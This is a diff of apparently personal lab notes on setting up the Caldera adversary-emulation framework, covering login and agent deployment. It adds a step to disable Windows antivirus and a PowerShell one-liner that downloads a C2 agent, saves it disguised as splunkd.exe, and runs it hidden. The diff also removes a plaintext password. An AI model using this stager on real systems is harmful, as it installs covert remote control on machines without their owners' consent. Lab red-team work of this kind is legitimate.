@@ -8,15 +8,27 @@ Reference: https://caldera.readthedocs.io/en/latest/Installing-CALDERA.html
 <br>💡 We needed to install python3 and python3-pip 
 <br>💡 Find password for red in caldera/conf/local.yml
 
-Username: red 
-<br>Password: Q6h4wlvAdtnjqmcaB5UpZOusKQunS2agMoN_RxNMdCw
+## Login
+1. Browse to 127.0.0.1:8888 
+2. Username: red
+3. Password is located in caldera/conf/local.yml
 
-# Agent Install
+# How to use Caldera
+## Agents
+### Agent Install
 
 Agent install is earily similar to wazuh, you click deploy an agent, choose which OS your agent is on, choose which type of caldera to install (sandcat) and configure the agents contact to be the c2 server (deployer) which we managed to be mgmt01 (172.16.150.10) <br>
 Reference: https://readthedocs.org/projects/caldera/downloads/pdf/latest/
 
-1. turn off windows antivirus
+1. Turn off Windows Anti-virus real-time protection
+2. Run the provided command 
+<pre>
+$server="http://172.16.150.10:8888";$url="$server/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$wc.Headers.add("gocat-extensions", "");$data=$wc.DownloadData($url);get-process | ? {$_.modules.filename -like "C:\Users\Public\splunkd.exe"} | stop-process -f;rm -force "C:\Users\Public\splunkd.exe" -ea ignore;[io.file]::WriteAllBytes("C:\Users\Public\splunkd.exe",$data) | Out-Null;Start-Process -FilePath C:\Users\Public\splunkd.exe -ArgumentList "-server $server -group red" -WindowStyle hidden;
+</pre>
+3. Done!
+![image](https://user-images.githubusercontent.com/71150744/235331283-2cbbf8d8-536f-43b9-b3ad-64ce74995f1f.png)
+
+
 
 # TTP 1 masquereding built in system executable
 
